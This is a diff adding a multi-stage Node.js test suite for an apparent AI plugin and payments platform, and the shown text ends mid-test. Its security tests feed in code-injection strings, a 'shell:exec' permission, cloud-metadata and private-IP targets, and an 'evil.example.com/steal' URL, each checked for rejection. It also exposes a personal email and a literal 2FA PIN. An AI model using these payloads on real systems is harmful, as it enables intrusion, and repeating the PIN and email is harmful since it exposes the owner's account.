@@ -1,0 +1,2631 @@
+import test from 'node:test';
+import assert from 'node:assert/strict';
+import fs from 'node:fs';
+import path from 'node:path';
+import WebSocket from 'ws';
+import {
+  blockUser,
+  getGroupAvatar,
+  getIceServerConfig,
+  getServerReadReceipts,
+  getUserCommsPreferences,
+  isBlockedEitherWay,
+  isServerMutedForUser,
+  listBlockedUsers,
+  listCallHistoryForUser,
+  markCallAnswered,
+  markCallEnded,
+  markServerReadForUser,
+  recordCallStarted,
+  setGroupAvatar,
+  setServerMutedForUser,
+  submitCommsAbuseReport,
+  unblockUser,
+  updateUserCommsPreferences,
+} from '../server/commsStore.ts';
+import { shouldAllowPushForUser } from '../server/pushService.ts';
+import {
+  addAssistantReview,
+  addPluginReview,
+  applyAdminModeration,
+  createCommunityReport,
+  createCustomAssistant,
+  createOrSubmitPlugin,
+  decryptUserPluginCredentialInternal,
+  deleteOwnedAssistant,
+  deleteOwnedPlugin,
+  deleteUserPluginCredential,
+  getAdminModerationOverview,
+  getCommunityCatalog,
+  getPluginById,
+  getSharedAssistantBySlug,
+  getUserPluginCredentialInfo,
+  installPluginForUser,
+  isHostSafeForWebhook,
+  saveUserPluginCredential,
+  toggleSaveAssistantForUser,
+  uninstallPluginForUser,
+  updateOwnedPlugin,
+  updateUserPluginInstallState,
+  validatePluginManifest,
+} from '../server/communityHubStore.ts';
+import {
+  evaluateSafeMathExpression,
+  executeSandboxedPlugin,
+  runDeterministicTransform,
+  tryConvertUnits,
+  validateSafeWebhookTarget,
+} from '../server/pluginRuntime.ts';
+import {
+  buildVerifiedUpiCheckoutIntent,
+  getOwnerPayoutSummary,
+  getPublicUpiStatus,
+  isValidCryptoTxHash,
+  isValidEvmAddress,
+  maskUpiId,
+  maskWalletAddress,
+  saveEncryptedOwnerPayoutConfig,
+  SUPPORTED_CRYPTO_CHAINS,
+  validateUpiTransactionIdFormat,
+  verifyAndLockUtrSubmission,
+} from '../server/payoutVault.ts';
+import { generateOfflineAiResponse } from '../src/lib/offlineEngine.ts';
+import { screenStudioContentSafety } from '../server/studioSafety.ts';
+import { DEFAULT_SHOP_ITEMS } from '../src/types/apex.ts';
+import {
+  REGION_PROFILES,
+  convertShopItemPriceToRegion,
+  formatRegionalMoney,
+} from '../src/lib/regionalPricing.ts';
+import {
+  DAILY_GUEST_LIMIT,
+  GUEST_SESSION_COOKIE_NAME,
+  GuestQuotaManager,
+  createSignedGuestSessionToken,
+  verifySignedGuestSessionToken,
+  validateGuestChatPayload,
+} from '../server/guestQuotaStore.ts';
+import {
+  canClaimStandaloneFounderCode,
+  claimStandaloneFounderCode,
+  verifyOwnerTwoFactorSessionToken,
+  verifyStandaloneFounderCode,
+} from '../server/ownerTwoFactor.ts';
+import {
+  PERSONAL_QUOTA_ERROR_MESSAGE,
+  USER_API_KEY_STORAGE_KEY,
+  clearPersonalKey,
+  getActivePersonalKey,
+  isPersonalKeyRemembered,
+  resolveInitialAccessMode,
+  sanitizeGeminiErrorText,
+  savePersonalKey,
+  streamPersonalKeyChat,
+  validatePersonalGeminiApiKey,
+} from '../src/lib/byokGeminiClient.ts';
+
+const BASE_URL = (process.env.APEXNOVA_TEST_URL || 'http://127.0.0.1:3000').replace(/\/+$/, '');
+const ROOT = process.cwd();
+
+async function fetchJson(route, options = {}) {
+  const res = await fetch(`${BASE_URL}${route}`, options);
+  const text = await res.text();
+  let json = null;
+  try {
+    json = JSON.parse(text);
+  } catch {
+    // non-json response
+  }
+  return { status: res.status, headers: res.headers, text, json };
+}
+
+// ============================================================================
+// STAGE 1: UNIT TESTS (Core Logic, Safe Math, Transforms, Manifest Validation)
+// ============================================================================
+test('Stage 1 [Unit]: Safe recursive-descent math parser evaluates arithmetic & rejects code injection', () => {
+  assert.equal(evaluateSafeMathExpression('(245 * 2) + sqrt(144)'), 502);
+  assert.equal(Math.round(evaluateSafeMathExpression('pow(2, 10) - 24')), 1000);
+  assert.throws(() => evaluateSafeMathExpression('process.exit(1)'), /Invalid|Unsupported|Unknown/i);
+  assert.throws(() => evaluateSafeMathExpression("require('fs')"), /Invalid|Unsupported|Unknown/i);
+  assert.throws(() => evaluateSafeMathExpression('10 / 0'), /Division by zero/i);
+});
+
+test('Stage 1 [Unit]: Unit converter & deterministic JSON/CSV/word transforms work accurately', () => {
+  const conv = tryConvertUnits('100 km to mi');
+  assert.ok(conv && Math.abs(conv.result - 62.1371) < 0.01);
+
+  const temp = tryConvertUnits('0 C to F');
+  assert.ok(temp && Math.abs(temp.result - 32) < 0.01);
+
+  const csv = runDeterministicTransform('csv_to_markdown', 'name,score\nAlpha,95\nBeta,88');
+  assert.ok(csv.outputText.includes('| Alpha | 95 |'));
+  assert.ok(csv.outputText.includes('| Beta | 88 |'));
+
+  const stats = runDeterministicTransform('word_stats', 'ApexNova builds fast and safe plugins.');
+  assert.ok(stats.outputText.includes('**Words**: 6'));
+});
+
+test('Stage 1 [Unit]: Plugin manifest validator enforces schema, semver, permissions, and paid notices', () => {
+  const valid = validatePluginManifest({
+    apiVersion: '1.0',
+    name: 'Unit Test Valid Plugin',
+    version: '1.2.3',
+    category: 'coding',
+    description: 'A valid sandboxed plugin description over fifteen chars.',
+    documentation: 'Detailed usage instructions that explain how to run this plugin safely.',
+    permissions: ['ai:prompt'],
+    dataAccessNotice: 'Processes only text explicitly pasted by the user.',
+    runtime: {
+      type: 'prompt_tool',
+      promptTemplate: 'Summarize carefully:\n{{input}}',
+    },
+  });
+  assert.equal(valid.valid, true);
+  assert.deepEqual(valid.errors, []);
+
+  const invalid = validatePluginManifest({
+    apiVersion: '9.9',
+    name: 'X',
+    version: 'bad-ver',
+    category: 'invalid_cat',
+    description: 'short',
+    documentation: 'short',
+    permissions: ['shell:exec'],
+    isPaid: true,
+    dataAccessNotice: 'no',
+    runtime: { type: 'prompt_tool', promptTemplate: 'Missing placeholder' },
+  });
+  assert.equal(invalid.valid, false);
+  assert.ok(invalid.errors.length >= 5);
+});
+
+// ============================================================================
+// STAGE 2: INTEGRATION TESTS (Live Server APIs, Catalog, Sandboxed Execution)
+// ============================================================================
+test('Stage 2 [Integration]: /api/health, /api/community/catalog, and manifest validation endpoint', async () => {
+  const health = await fetchJson('/api/health');
+  assert.equal(health.status, 200);
+  assert.equal(health.json?.ok, true);
+
+  const catalog = await fetchJson('/api/community/catalog');
+  assert.equal(catalog.status, 200);
+  assert.equal(catalog.json?.apiVersion, '1.0');
+  assert.ok(Array.isArray(catalog.json?.plugins) && catalog.json.plugins.length >= 5);
+  assert.ok(Array.isArray(catalog.json?.assistants) && catalog.json.assistants.length >= 2);
+
+  const validateRes = await fetchJson('/api/community/plugins/validate', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      name: 'API Validate Test',
+      version: '1.0.0',
+      category: 'utilities',
+      description: 'Tests live HTTP manifest validation endpoint cleanly.',
+      documentation: 'Pass valid fields to confirm validation succeeds over HTTP.',
+      permissions: ['text:transform'],
+      dataAccessNotice: 'Only user-submitted text is processed in memory.',
+      runtime: { type: 'template_transform', transformOperation: 'word_stats' },
+    }),
+  });
+  assert.equal(validateRes.status, 200);
+  assert.equal(validateRes.json?.valid, true);
+});
+
+test('Stage 2 [Integration]: Live sandboxed plugin execution via POST /api/community/plugins/:id/execute', async () => {
+  const mathRes = await fetchJson('/api/community/plugins/plg_official_math_calc/execute', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ input: '(125 * 4) + 50' }),
+  });
+  assert.equal(mathRes.status, 200);
+  assert.equal(mathRes.json?.ok, true);
+  assert.ok(String(mathRes.json?.outputText).includes('550'));
+
+  const csvRes = await fetchJson('/api/community/plugins/plg_official_json_csv/execute', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ input: 'city,pop\nTokyo,14000000\nSeoul,9700000' }),
+  });
+  assert.equal(csvRes.status, 200);
+  assert.equal(csvRes.json?.ok, true);
+  assert.ok(String(csvRes.json?.outputText).includes('Tokyo'));
+});
+
+// ============================================================================
+// STAGE 3: END-TO-END LIFECYCLE TESTS (Create, Review, Install, Update, Execute, Remove)
+// ============================================================================
+test('Stage 3 [E2E]: Full Plugin & Custom Assistant lifecycle with Admin approval and clean teardown', async () => {
+  const creator = { uid: 'test_uid_creator_e2e', name: 'Test Creator', isAdmin: false };
+  const otherUser = { uid: 'test_uid_user_e2e', name: 'Test User', isAdmin: false };
+  const admin = { uid: 'test_uid_admin_e2e', name: 'khamesravansh@gmail.com' };
+
+  let createdPluginId = null;
+  let createdAssistantId = null;
+
+  try {
+    // 1. Submit community plugin -> MUST start in pending_review and NOT appear in public catalog
+    const submitted = createOrSubmitPlugin(creator, {
+      apiVersion: '1.0',
+      name: 'E2E Word Counter Plugin',
+      version: '1.0.0',
+      category: 'utilities',
+      description: 'Counts words, sentences, and reading time inside the sandbox.',
+      documentation: 'Paste any paragraph to compute exact word and character counts.',
+      permissions: ['text:transform'],
+      dataAccessNotice: 'Text is processed deterministically in memory and never stored.',
+      runtime: { type: 'template_transform', transformOperation: 'word_stats' },
+    });
+    assert.equal(submitted.ok, true);
+    createdPluginId = submitted.plugin.id;
+    assert.equal(submitted.plugin.status, 'pending_review');
+
+    const catalogBeforeApproval = getCommunityCatalog(null);
+    assert.equal(
+      catalogBeforeApproval.plugins.some((p) => p.id === createdPluginId),
+      false,
+      'Unapproved plugin must NOT leak into public catalog'
+    );
+
+    // 2. Non-creator cannot install pending plugin
+    const blockedInstall = installPluginForUser(otherUser, createdPluginId);
+    assert.equal(blockedInstall.ok, false);
+
+    // 3. Admin approves plugin -> appears in public catalog
+    const approved = applyAdminModeration(admin, {
+      targetType: 'plugin',
+      targetId: createdPluginId,
+      action: 'approve',
+      note: 'Verified safe deterministic transform.',
+    });
+    assert.equal(approved.ok, true);
+
+    const catalogAfterApproval = getCommunityCatalog(null);
+    assert.equal(
+      catalogAfterApproval.plugins.some((p) => p.id === createdPluginId),
+      true
+    );
+
+    // 4. User installs, toggles, updates, executes, reviews, and reports plugin
+    const installed = installPluginForUser(otherUser, createdPluginId);
+    assert.equal(installed.ok, true);
+    assert.equal(installed.record.enabled, true);
+
+    const disabled = updateUserPluginInstallState(otherUser, createdPluginId, { enabled: false });
+    assert.equal(disabled.ok, true);
+    assert.equal(disabled.record.enabled, false);
+
+    const updatedVer = updateOwnedPlugin(
+      { uid: admin.uid, name: admin.name, isAdmin: true },
+      createdPluginId,
+      { version: '1.1.0', releaseNotes: 'Improved stats formatting.' }
+    );
+    assert.equal(updatedVer.ok, true);
+    assert.equal(updatedVer.plugin.version, '1.1.0');
+
+    const updatedInstall = updateUserPluginInstallState(otherUser, createdPluginId, {
+      enabled: true,
+      updateToLatest: true,
+    });
+    assert.equal(updatedInstall.ok, true);
+    assert.equal(updatedInstall.record.installedVersion, '1.1.0');
+
+    const exec = await executeSandboxedPlugin({
+      plugin: updatedVer.plugin,
+      input: 'One two three four five.',
+      callerUid: otherUser.uid,
+    });
+    assert.equal(exec.ok, true);
+    assert.ok(exec.outputText.includes('**Words**: 5'));
+
+    const rev = addPluginReview(otherUser, createdPluginId, 5, 'Fast and accurate tool!');
+    assert.equal(rev.ok, true);
+    assert.equal(rev.plugin.averageRating, 5);
+
+    const rep = createCommunityReport(otherUser, {
+      targetType: 'plugin',
+      targetId: createdPluginId,
+      reason: 'other',
+      details: 'Routine E2E verification test report.',
+    });
+    assert.equal(rep.ok, true);
+
+    const resolvedRep = applyAdminModeration(admin, {
+      targetType: 'report',
+      targetId: rep.report.id,
+      action: 'resolve_report',
+      note: 'Verified test report.',
+    });
+    assert.equal(resolvedRep.ok, true);
+
+    // 5. Custom Assistant create (even PRIVATE/UNLISTED MUST start in pending_review) -> blocked until Owner approves
+    const privateAstRes = createCustomAssistant(creator, {
+      name: 'E2E Private Assistant',
+      category: 'productivity',
+      description: 'Private custom assistant that must still await Owner approval.',
+      instructions: 'Help draft concise checklists.',
+      responseStyle: 'concise',
+      visibility: 'private',
+      version: '1.0.0',
+    });
+    assert.equal(privateAstRes.ok, true);
+    assert.equal(
+      privateAstRes.assistant.status,
+      'pending_review',
+      'Private non-admin custom assistant MUST require Owner approval'
+    );
+    assert.equal(getSharedAssistantBySlug(privateAstRes.assistant.shareSlug), null);
+    const blockedSavePrivate = toggleSaveAssistantForUser(otherUser, privateAstRes.assistant.id);
+    assert.equal(blockedSavePrivate.ok, false, 'Unapproved assistant must not be savable by non-admin users');
+    deleteOwnedAssistant(creator, privateAstRes.assistant.id);
+
+    const astRes = createCustomAssistant(creator, {
+      name: 'E2E Study Mentor',
+      category: 'learning',
+      description: 'Guides learners with concise explanations and practice questions.',
+      instructions: 'Always explain concepts step by step and end with one check question.',
+      responseStyle: 'socratic',
+      visibility: 'unlisted',
+      version: '1.0.0',
+      enabledPluginIds: ['plg_official_math_calc'],
+      knowledgeFiles: [
+        { name: 'notes.txt', mimeType: 'text/plain', size: 128, excerpt: 'F = m * a' },
+      ],
+    });
+    assert.equal(astRes.ok, true);
+    createdAssistantId = astRes.assistant.id;
+    assert.equal(astRes.assistant.status, 'pending_review');
+    assert.equal(getSharedAssistantBySlug(astRes.assistant.shareSlug), null);
+
+    const astApproved = applyAdminModeration(admin, {
+      targetType: 'assistant',
+      targetId: createdAssistantId,
+      action: 'approve',
+    });
+    assert.equal(astApproved.ok, true);
+    assert.ok(getSharedAssistantBySlug(astRes.assistant.shareSlug));
+
+    const saved = toggleSaveAssistantForUser(otherUser, createdAssistantId);
+    assert.equal(saved.ok, true);
+    assert.equal(saved.saved, true);
+
+    const astRev = addAssistantReview(otherUser, createdAssistantId, 5, 'Super clear tutor.');
+    assert.equal(astRev.ok, true);
+
+    // 6. Uninstall & delete
+    uninstallPluginForUser(otherUser, createdPluginId);
+    const delPlg = deleteOwnedPlugin(creator, createdPluginId);
+    assert.equal(delPlg.ok, true);
+    createdPluginId = null;
+
+    const delAst = deleteOwnedAssistant(creator, createdAssistantId);
+    assert.equal(delAst.ok, true);
+    createdAssistantId = null;
+  } finally {
+    if (createdPluginId) {
+      uninstallPluginForUser(otherUser, createdPluginId);
+      deleteOwnedPlugin({ uid: admin.uid, name: admin.name, isAdmin: true }, createdPluginId);
+    }
+    if (createdAssistantId) {
+      deleteOwnedAssistant({ uid: admin.uid, name: admin.name, isAdmin: true }, createdAssistantId);
+    }
+  }
+});
+
+// ============================================================================
+// STAGE 4: SECURITY TESTS (RBAC, Auth, SSRF, Encrypted Vault Isolation)
+// ============================================================================
+test('Stage 4 [Security]: Admin & authenticated endpoints reject unauthenticated and forged requests', async () => {
+  const adminNoAuth = await fetchJson('/api/community/admin/overview');
+  assert.equal(adminNoAuth.status, 401);
+
+  const adminForged = await fetchJson('/api/community/admin/overview', {
+    headers: { Authorization: 'Bearer fake.invalid.jwt' },
+  });
+  assert.equal(adminForged.status, 403);
+
+  const modForged = await fetchJson('/api/community/admin/moderate', {
+    method: 'POST',
+    headers: {
+      'Content-Type': 'application/json',
+      Authorization: 'Bearer fake.invalid.jwt',
+    },
+    body: JSON.stringify({ targetType: 'plugin', targetId: 'plg_official_math_calc', action: 'suspend' }),
+  });
+  assert.equal(modForged.status, 403);
+
+  const submitNoAuth = await fetchJson('/api/community/plugins', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ name: 'Anon Plugin' }),
+  });
+  assert.equal(submitNoAuth.status, 401);
+
+  const vaultNoAuth = await fetchJson('/api/community/plugins/plg_official_math_calc/credentials', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ secret: 'sk_test_1234567890' }),
+  });
+  assert.equal(vaultNoAuth.status, 401);
+
+  const sourceZipBlocked = await fetchJson('/api/export/project-zip');
+  assert.equal(sourceZipBlocked.status, 403, 'Platform source code download endpoint must remain disabled');
+});
+
+test('Stage 4 [Security]: SSRF guard blocks localhost, private IPs, metadata IPs, HTTP, and undeclared hosts', async () => {
+  assert.equal(isHostSafeForWebhook('localhost'), false);
+  assert.equal(isHostSafeForWebhook('127.0.0.1'), false);
+  assert.equal(isHostSafeForWebhook('169.254.169.254'), false);
+  assert.equal(isHostSafeForWebhook('10.0.0.5'), false);
+  assert.equal(isHostSafeForWebhook('192.168.1.10'), false);
+  assert.equal(isHostSafeForWebhook('metadata.google.internal'), false);
+
+  await assert.rejects(
+    () => validateSafeWebhookTarget('http://api.github.com/repos/foo/bar', ['api.github.com']),
+    /HTTPS/i
+  );
+  await assert.rejects(
+    () => validateSafeWebhookTarget('https://169.254.169.254/latest/meta-data/', ['169.254.169.254']),
+    /private|disallowed/i
+  );
+  await assert.rejects(
+    () => validateSafeWebhookTarget('https://evil.example.com/steal', ['api.github.com']),
+    /allowedHosts/i
+  );
+});
+
+test('Stage 4 [Security]: AES-256-GCM credential vault encrypts at rest & enforces strict per-user isolation', () => {
+  const secretValue = 'apex_secret_token_987654321_very_private';
+  const uidA = 'vault_test_user_a';
+  const uidB = 'vault_test_user_b';
+  const pluginId = 'plg_official_github_repo_lookup';
+
+  try {
+    const saved = saveUserPluginCredential(uidA, 'User A', pluginId, secretValue);
+    assert.ok(saved.maskedPreview && !saved.maskedPreview.includes(secretValue));
+
+    // Verify plaintext NEVER appears on disk in vault file
+    const vaultRaw = fs.readFileSync(path.join(ROOT, 'data/community-vault.json'), 'utf8');
+    assert.equal(vaultRaw.includes(secretValue), false, 'Plaintext secret must NEVER exist on disk');
+
+    // User A decrypts cleanly; User B gets null (strict cross-user isolation)
+    assert.equal(decryptUserPluginCredentialInternal(uidA, pluginId), secretValue);
+    assert.equal(decryptUserPluginCredentialInternal(uidB, pluginId), null);
+    assert.equal(getUserPluginCredentialInfo(uidB, pluginId).hasCredential, false);
+  } finally {
+    deleteUserPluginCredential(uidA, 'User A', pluginId);
+    assert.equal(decryptUserPluginCredentialInternal(uidA, pluginId), null);
+  }
+});
+
+// ============================================================================
+// STAGE 5: COMPATIBILITY TESTS (Web, Windows, Android, iOS, itch.io, CI)
+// ============================================================================
+test('Stage 5 [Compatibility]: Multi-platform configs, Electron hardening, and CI workflow exist & validate', () => {
+  // Windows Electron wrapper security flags
+  const winPkg = JSON.parse(fs.readFileSync(path.join(ROOT, 'desktop/windows/package.json'), 'utf8'));
+  assert.equal(winPkg.build?.appId, 'ai.apexnova.desktop');
+  const winMain = fs.readFileSync(path.join(ROOT, 'desktop/windows/main.cjs'), 'utf8');
+  assert.ok(winMain.includes('nodeIntegration: false'));
+  assert.ok(winMain.includes('contextIsolation: true'));
+  assert.ok(winMain.includes('sandbox: true'));
+
+  // Android, iOS, itch.io, Web PWA, Docs & CI artifacts present
+  for (const rel of [
+    'android/app/build.gradle',
+    'capacitor.config.ts',
+    'scripts/build-itch-bundle.sh',
+    'scripts/build-ios-release.sh',
+    'scripts/build-windows-release.sh',
+    'docs/PLUGIN_API_V1.md',
+    'PUBLISH_EVERYWHERE.md',
+    '.github/workflows/ci.yml',
+  ]) {
+    assert.ok(fs.existsSync(path.join(ROOT, rel)), `Expected platform asset missing: ${rel}`);
+  }
+});
+
+// ============================================================================
+// STAGE 6: PERFORMANCE TESTS (Latency, Concurrency & Memory Stability)
+// ============================================================================
+test('Stage 6 [Performance]: Health, catalog latency, and 25 concurrent sandboxed executions stay fast & stable', async () => {
+  const t0 = performance.now();
+  const h = await fetchJson('/api/health');
+  const healthMs = performance.now() - t0;
+  assert.equal(h.status, 200);
+  assert.ok(healthMs < 500, `Health latency too slow: ${healthMs.toFixed(1)}ms`);
+
+  const t1 = performance.now();
+  const c = await fetchJson('/api/community/catalog');
+  const catalogMs = performance.now() - t1;
+  assert.equal(c.status, 200);
+  assert.ok(catalogMs < 500, `Catalog latency too slow: ${catalogMs.toFixed(1)}ms`);
+
+  const rssBefore = process.memoryUsage().rss;
+  const plugin = getPluginById('plg_official_math_calc');
+  assert.ok(plugin);
+
+  const t2 = performance.now();
+  const results = await Promise.all(
+    Array.from({ length: 25 }, (_, i) =>
+      executeSandboxedPlugin({
+        plugin,
+        input: `(${i + 1} * 12) + sqrt(144)`,
+        callerUid: null,
+      })
+    )
+  );
+  const batchMs = performance.now() - t2;
+  assert.equal(results.every((r) => r.ok), true);
+  assert.ok(batchMs < 1000, `25 concurrent executions took too long: ${batchMs.toFixed(1)}ms`);
+
+  const rssGrowthMb = (process.memoryUsage().rss - rssBefore) / (1024 * 1024);
+  assert.ok(rssGrowthMb < 64, `Excessive memory growth during concurrent run: ${rssGrowthMb.toFixed(1)} MB`);
+});
+
+// ============================================================================
+// STAGE 7: REGRESSION TESTS (Existing Features, White-Label, 2FA Hash, Instant Read Aloud)
+// ============================================================================
+test('Stage 7 [Regression]: Core APEXNOVA endpoints, white-label hygiene, 2FA hash & instant Read Aloud intact', async () => {
+  const providers = await fetchJson('/api/providers');
+  assert.equal(providers.status, 200);
+  assert.equal(/gemini|ai studio/i.test(providers.text), false, 'Leaked upstream vendor label in /api/providers');
+
+  const models = await fetchJson('/api/models');
+  assert.equal(models.status, 200);
+  assert.equal(/gemini|ai studio/i.test(models.text), false, 'Leaked upstream vendor label in /api/models');
+
+  const privacy = await fetchJson('/privacy');
+  assert.equal(privacy.status, 200);
+  assert.ok(privacy.text.includes('APEXNOVA AI Privacy Policy'));
+
+  const assetLinks = await fetchJson('/.well-known/assetlinks.json');
+  assert.equal(assetLinks.status, 200);
+
+  // Verify hashed 2FA store never stores plaintext PIN
+  const twoFaPath = path.join(ROOT, 'data/owner-2fa.json');
+  if (fs.existsSync(twoFaPath)) {
+    const raw2fa = fs.readFileSync(twoFaPath, 'utf8');
+    assert.equal(raw2fa.includes('261815'), false, 'Plaintext 2FA PIN must NEVER exist in owner-2fa.json');
+  }
+
+  // Verify instant speech synthesis path exists in MessageItem.tsx
+  const msgSrc = fs.readFileSync(path.join(ROOT, 'src/components/MessageItem.tsx'), 'utf8');
+  assert.ok(msgSrc.includes('TTS_AUDIO_CACHE') && msgSrc.includes('pickBestNativeVoice'));
+});
+
+// ============================================================================
+// STAGE 8: FAILURE & RESILIENCE TESTS (Invalid Plugins, Suspended Tools, Missing IDs)
+// ============================================================================
+test('Stage 8 [Failure]: Invalid inputs, missing IDs, and suspended plugins fail cleanly without crashing', async () => {
+  const missing = await fetchJson('/api/community/plugins/plg_does_not_exist/execute', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ input: '2+2' }),
+  });
+  assert.equal(missing.status, 404);
+
+  const emptyInput = await fetchJson('/api/community/plugins/plg_official_math_calc/execute', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ input: '   ' }),
+  });
+  assert.equal(emptyInput.status, 400);
+  assert.equal(emptyInput.json?.ok, false);
+
+  const badMath = await fetchJson('/api/community/plugins/plg_official_math_calc/execute', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ input: '((1 + 2' }),
+  });
+  assert.equal(badMath.status, 400);
+  assert.equal(badMath.json?.ok, false);
+
+  const missingShare = await fetchJson('/api/community/assistants/share/does-not-exist-slug');
+  assert.equal(missingShare.status, 404);
+
+  // Verify suspended plugin cannot execute
+  const officialMath = getPluginById('plg_official_math_calc');
+  assert.ok(officialMath);
+  const suspendedRes = await executeSandboxedPlugin({
+    plugin: { ...officialMath, status: 'suspended' },
+    input: '2 + 2',
+    callerUid: null,
+  });
+  assert.equal(suspendedRes.ok, false);
+  assert.match(suspendedRes.error || '', /disabled|moderation/i);
+
+  // Verify Admin overview returns clean structure
+  const overview = getAdminModerationOverview();
+  assert.ok(Array.isArray(overview.auditLog));
+});
+
+// ============================================================================
+// STAGE 9: CONFIDENTIAL 100% DIRECT UPI VAULT & ANTI-SCAM VERIFICATION TESTS
+// ============================================================================
+test('Stage 9 [Payments & Security]: UPI endpoints enforce auth, encrypt at rest, generate local QR, and block fake/duplicate UTRs', async () => {
+  // 1. Live HTTP auth guards on confidential payment routes
+  const statusRes = await fetchJson('/api/payments/upi-status');
+  assert.equal(statusRes.status, 200);
+  assert.equal(statusRes.json?.feePercent, 0);
+  assert.equal(statusRes.json?.payoutMode, 'upi_direct_100');
+
+  const intentNoAuth = await fetchJson('/api/payments/upi-intent', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ itemId: 'sub_starter', billingCycle: 'monthly', quantity: 1 }),
+  });
+  assert.equal(intentNoAuth.status, 401);
+
+  const intentForged = await fetchJson('/api/payments/upi-intent', {
+    method: 'POST',
+    headers: {
+      'Content-Type': 'application/json',
+      Authorization: 'Bearer forged.invalid.token',
+    },
+    body: JSON.stringify({ itemId: 'sub_starter', billingCycle: 'monthly', quantity: 1 }),
+  });
+  assert.equal(intentForged.status, 403);
+
+  const utrNoAuth = await fetchJson('/api/payments/verify-utr-submission', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ intentId: 'upi_fake', utr: '431298765432' }),
+  });
+  assert.equal(utrNoAuth.status, 401);
+
+  const ownerVaultNoAuth = await fetchJson('/api/payments/owner-payout-config');
+  assert.equal(ownerVaultNoAuth.status, 401);
+
+  const ownerVaultForged = await fetchJson('/api/payments/owner-payout-config', {
+    method: 'PUT',
+    headers: {
+      'Content-Type': 'application/json',
+      Authorization: 'Bearer forged.invalid.token',
+    },
+    body: JSON.stringify({ upiId: 'attacker@okaxis' }),
+  });
+  assert.equal(ownerVaultForged.status, 403);
+
+  // 2. Unit + E2E test of encrypted vault, local QR generation, catalog pricing & UTR replay lock
+  const vaultFile = path.join(ROOT, 'data/payout-vault.json');
+  const intentsFile = path.join(ROOT, 'data/payment-intents.json');
+  const prevVault = fs.existsSync(vaultFile) ? fs.readFileSync(vaultFile, 'utf8') : null;
+  const prevIntents = fs.existsSync(intentsFile) ? fs.readFileSync(intentsFile, 'utf8') : null;
+  const syntheticUpi = 'apexnova.merchant.test@okaxis';
+
+  try {
+    const saved = saveEncryptedOwnerPayoutConfig({
+      upiId: syntheticUpi,
+      payeeName: 'APEXNOVA AI',
+      enforceUpiOnly: true,
+      updatedBy: 'khamesravansh@gmail.com',
+    });
+    assert.equal(saved.configured, true);
+    assert.equal(saved.maskedUpi, maskUpiId(syntheticUpi));
+    assert.equal(saved.maskedUpi.includes(syntheticUpi), false);
+
+    // Ensure plaintext UPI NEVER appears in encrypted vault file on disk
+    const encryptedDiskRaw = fs.readFileSync(vaultFile, 'utf8');
+    assert.equal(
+      encryptedDiskRaw.includes(syntheticUpi),
+      false,
+      'Plaintext UPI must NEVER exist on disk in data/payout-vault.json'
+    );
+
+    // Public status never exposes raw or masked UPI
+    const pubStatus = getPublicUpiStatus();
+    assert.equal(pubStatus.upiConfigured, true);
+    assert.equal(JSON.stringify(pubStatus).includes(syntheticUpi), false);
+    assert.equal(getOwnerPayoutSummary().configured, true);
+
+    // Generate verified checkout intent for official catalog item (server-authoritative INR pricing)
+    const intent = await buildVerifiedUpiCheckoutIntent({
+      buyerUid: 'test_buyer_upi_1',
+      itemId: 'sub_starter',
+      billingCycle: 'monthly',
+      quantity: 1,
+      customItemUsdCents: 100, // tampered client price MUST be ignored for official catalog items!
+    });
+    assert.equal(intent.ok, true);
+    assert.equal(intent.priceSource, 'catalog_verified');
+    assert.ok(intent.amountInrPaise >= 20000, 'Must enforce server catalog INR price, not tampered client amount');
+    assert.ok(intent.upiUri.startsWith('upi://pay?'));
+    assert.ok(intent.upiUri.includes('cu=INR'));
+    assert.ok(intent.qrDataUrl.startsWith('data:image/png;base64,'));
+    assert.ok(intent.orderRef.startsWith('APX'));
+
+    // Reject unknown item without valid custom price
+    await assert.rejects(
+      () =>
+        buildVerifiedUpiCheckoutIntent({
+          buyerUid: 'test_buyer_upi_1',
+          itemId: 'unknown_fake_item',
+          billingCycle: 'one_time',
+          quantity: 1,
+        }),
+      /Unknown or invalid catalog item/i
+    );
+
+    // Reject dummy/fake UTRs
+    assert.throws(
+      () =>
+        verifyAndLockUtrSubmission({
+          buyerUid: 'test_buyer_upi_1',
+          intentId: intent.intentId,
+          utr: '123456789012',
+        }),
+      /invalid/i
+    );
+
+    // Accept real unique 12-digit UTR once
+    const uniqueUtr = `4312${String(Date.now()).slice(-8)}`;
+    const verified = verifyAndLockUtrSubmission({
+      buyerUid: 'test_buyer_upi_1',
+      intentId: intent.intentId,
+      utr: uniqueUtr,
+    });
+    assert.equal(verified.ok, true);
+    assert.equal(verified.normalizedUtr, uniqueUtr);
+    assert.equal(verified.isStandard12DigitUtr, true);
+
+    // Block duplicate replay of the same UTR on a second intent
+    const intent2 = await buildVerifiedUpiCheckoutIntent({
+      buyerUid: 'test_buyer_upi_2',
+      itemId: 'sub_starter',
+      billingCycle: 'monthly',
+      quantity: 1,
+    });
+    assert.throws(
+      () =>
+        verifyAndLockUtrSubmission({
+          buyerUid: 'test_buyer_upi_2',
+          intentId: intent2.intentId,
+          utr: uniqueUtr,
+        }),
+      /already been submitted/i
+    );
+  } finally {
+    if (prevVault !== null) {
+      fs.writeFileSync(vaultFile, prevVault, { encoding: 'utf8', mode: 0o600 });
+    } else if (fs.existsSync(vaultFile)) {
+      fs.unlinkSync(vaultFile);
+    }
+    if (prevIntents !== null) {
+      fs.writeFileSync(intentsFile, prevIntents, { encoding: 'utf8', mode: 0o600 });
+    } else if (fs.existsSync(intentsFile)) {
+      fs.unlinkSync(intentsFile);
+    }
+  }
+});
+
+// ============================================================================
+// STAGE 10: FINANCIALS LEDGER, MULTIPLAYER SERVERS, ANNOUNCEMENTS, SHOWCASE, REWARDS & MAPS
+// ============================================================================
+test('Stage 10 [Financials & Multiplayer]: Auth guards, UPI format validation, public channels, and Maps validation', async () => {
